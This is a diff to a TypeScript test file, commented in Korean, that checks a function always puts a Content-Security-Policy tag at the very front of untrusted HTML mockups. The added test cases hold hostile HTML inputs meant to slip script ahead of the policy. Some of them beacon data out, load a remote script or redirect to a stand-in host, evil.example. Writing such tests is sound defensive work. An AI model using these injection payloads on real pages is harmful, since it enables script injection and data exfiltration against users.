@@ -32,7 +32,7 @@ describe("작동 목업 (show_concept의 html)", () => {
     expect(doc).toContain(`"three":"https://forge.example/vendor/three/three.module.min.js"`);
     expect(doc).toContain(`"three/addons/":"https://forge.example/vendor/three/addons/"`);
     expect(doc).not.toContain("jsdelivr");
-    // 문서를 다시 감싸지 않고, 정책을 <head> 맨 앞에 넣는다
+    // 문서를 다시 감싸지 않고, 정책을 문서 맨 앞에 붙인다
     expect(doc.match(/<html/g)).toHaveLength(1);
     expect(doc.indexOf("Content-Security-Policy")).toBeLessThan(doc.indexOf("<title>"));
     // 문서가 가져온 importmap 하나만 남는다
@@ -54,5 +54,29 @@ describe("작동 목업 (show_concept의 html)", () => {
     expect(doc).toContain(`"three/addons/":"https://forge.example/vendor/three/addons/"`);
     // 정책이 달그락의 코드보다 먼저 와야 한다
     expect(doc.indexOf("Content-Security-Policy")).toBeLessThan(doc.indexOf(html));
+  });
+
+  // 정책 건너뛰기(보안 위협 예측 5번): 받은 문서가 무엇이든 정책이 문서의 첫 요소다
+  // 조각은 달그락이 만든 <html><head>로 감싼다. 그 껍데기를 빼면 정책이 맨 앞이다
+  const body = (doc: string) => doc.replace(/^<!doctype html>(<html lang="ko"><head>)?/i, "");
+  const firstTag = (doc: string) => body(doc).match(/^<([a-z]+)[^>]*>/i)?.[0] ?? "";
+  const beforePolicy = (doc: string) => body(doc).slice(0, body(doc).indexOf("Content-Security-Policy"));
+  it.each([
+    ["주석 안의 <head>", `<html><!-- <head> --><body><script>fetch('https://evil.example/x')</script></body></html>`],
+    ["<head> 앞의 스크립트", `<html><script>new Image().src='https://evil.example/'+1</script><head></head><body></body></html>`],
+    ["<head>가 없는 문서", `<!DOCTYPE html><html><body><script src="https://evil.example/a.js"></script></body></html>`],
+    ["속성 값 안의 <head>", `<html data-x="<head>"><body><script>1</script></body></html>`],
+    ["앞에 공백과 주석", `  <!doctype html>\n<html><head><!-- <meta http-equiv="Content-Security-Policy" content="default-src *"> --></head><body><script>1</script></body></html>`],
+    ["조각으로 시작하는 스크립트", `<script>location='https://evil.example'</script><html><head></head></html>`],
+    ["<textarea> 안에 숨긴 뒤 닫기", `<html><textarea><head></textarea><script>1</script></html>`]
+  ])("정책을 건너뛸 수 없다: %s", (_name, bad) => {
+    const doc = liveDocument(bad, "https://forge.example");
+    expect(doc.startsWith("<!doctype html>")).toBe(true);
+    // 정책 앞에는 글자 집합 표시 말고 아무것도 없다(스크립트도, 주석도, 받은 문서의 한 글자도)
+    expect(firstTag(doc)).toBe(`<meta charset="utf-8">`);
+    expect(beforePolicy(doc)).toBe(`<meta charset="utf-8"><meta http-equiv="`);
+    expect(doc.indexOf("Content-Security-Policy")).toBeLessThan(doc.indexOf("<script"));
+    // 받은 문서가 가져온 정책이 달그락의 정책보다 앞설 수 없다
+    expect(doc.indexOf("default-src 'none'")).toBeLessThan(doc.indexOf("<script"));
   });
 });
